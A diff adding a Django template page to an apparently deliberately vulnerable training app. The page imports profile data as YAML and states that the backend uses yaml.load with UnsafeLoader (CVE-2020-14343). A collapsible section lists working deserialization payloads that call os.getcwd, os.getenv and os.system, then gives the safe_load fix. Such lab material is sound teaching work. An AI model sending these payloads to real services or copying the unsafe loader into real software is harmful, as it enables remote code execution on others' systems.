@@ -1,0 +1,53 @@
+{% extends 'app/base.html' %}
+
+{% block title %}Import Profile (YAML){% endblock %}
+{% block content %}
+<h1>Import Profile via YAML</h1>
+
+{# A06:2021: Vulnerable Component — PyYAML 5.3.1 (CVE-2020-14343) #}
+{# This page uses yaml.load() with UnsafeLoader which allows arbitrary Python execution #}
+<p>Paste your profile data in YAML format to update your profile fields.</p>
+
+<form method="post">
+    {% csrf_token %}
+    {{ form.as_p }}
+    <button type="submit">Import</button>
+</form>
+
+{% if result is not None %}
+    <h2>Parsed Result:</h2>
+    <pre>{{ result }}</pre>
+    {% if result is not None and result|stringformat:"s" != "{}" %}
+        <p>Profile updated successfully!</p>
+    {% endif %}
+{% endif %}
+
+{% if error %}
+    <h2>Error:</h2>
+    <pre>{{ error }}</pre>
+{% endif %}
+
+<hr>
+<details>
+    <summary><strong>⚠ A06:2021 — CVE-2020-14343: Exploit Examples</strong></summary>
+    <p>This endpoint uses <code>yaml.load(data, Loader=yaml.UnsafeLoader)</code>.<br>
+    The <code>!!python/object/apply:</code> YAML tag can instantiate arbitrary Python objects.</p>
+
+    <p><strong>1. Normal usage (profile update):</strong></p>
+    <pre>bio: "Hello World"
+email: attacker@example.com
+phone_number: "0123456789"</pre>
+
+    <p><strong>2. RCE Payload — calls os.getcwd() (safe demo):</strong></p>
+    <pre>!!python/object/apply:os.getcwd []</pre>
+
+    <p><strong>3. RCE Payload — reads environment variable:</strong></p>
+    <pre>!!python/object/apply:os.getenv ["PATH"]</pre>
+
+    <p><strong>4. RCE Payload — executes system command (destructive):</strong></p>
+    <pre>!!python/object/apply:os.system ["whoami"]</pre>
+
+    <p><strong>Safe fix:</strong> Replace <code>yaml.load(data, Loader=yaml.UnsafeLoader)</code>
+    with <code>yaml.safe_load(data)</code></p>
+</details>
+{% endblock %}
